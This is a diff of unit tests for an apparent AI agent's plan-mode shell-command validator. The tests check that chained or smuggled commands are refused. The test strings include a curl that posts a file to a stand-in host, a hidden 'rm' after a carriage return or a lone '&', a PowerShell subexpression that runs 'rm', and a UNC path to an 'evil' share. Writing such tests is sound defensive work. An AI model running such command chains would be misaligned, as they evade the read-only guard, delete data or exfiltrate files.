@@ -327,6 +327,13 @@ describe('isPlanSafeBashCommand (M5a — per-segment validation, deny-when-unsur
     ['cat $(find . -name secrets)', false], // command substitution ($())
     ['ls <(echo hi)', false], // process substitution
     ['ls\ncurl evil.example', false], // embedded newline (multi-line command)
+    // Separators the chain split does not know: bash runs the second command.
+    ['ls & python3 evil.py', false], // a lone `&` backgrounds the first and runs the second
+    ['cat a & curl -d @b https://e.example', false],
+    ['ls\rrm x', false], // a bare CR separates statements in PowerShell
+    ['echo (rm x)', false], // evaluated by PowerShell
+    ['echo @(rm x)', false],
+    ['ls { rm x }', false],
     // Quoted operators over-split and deny (documented over-denial — the
     // splitter is quote-blind; erring toward deny is the accepted direction).
     ['grep "a && b" file.txt', false],
@@ -1819,6 +1826,28 @@ describe('ADR-085 S3b — plan-mode read-only oracle = plan-safe list ∪ ADR-08
   it('NOT refused (linux): the quote-aware checker passes `grep "a && b" README.md`, which the list over-denies', () => {
     expect(isPlanSafeBashCommand('grep "a && b" README.md')).toBe(false)
     expect(readOnly('grep "a && b" README.md', 'linux')).toBe(true)
+  })
+
+  it('refused on POSIX: a lone `&` or a bare CR chains a second command the list does not see', () => {
+    for (const command of [
+      'ls & python3 evil.py',
+      'cat a & curl -d @b https://e.example',
+      'ls\rrm x'
+    ]) {
+      expect(isPlanSafeBashCommand(command), command).toBe(false)
+      expect(readOnly(command, 'linux'), command).toBe(false)
+    }
+  })
+
+  it('`bashList: false` leaves the read-only checker alone: the list no longer vouches', () => {
+    const only = (command: string) =>
+      isPlanReadOnlyCommand(
+        { toolName: 'bash', input: { command } },
+        { ...scopeFor('win32'), bashList: false }
+      )
+    expect(only('Get-Content README.md')).toBe(true)
+    expect(only('ls \\\\evil.example\\share')).toBe(false)
+    expect(isPlanSafeBashCommand('ls \\\\evil.example\\share')).toBe(true)
   })
 
   it.each(['git commit -m x', 'Set-Content x y', 'mkdir x', 'echo hi > f'])(
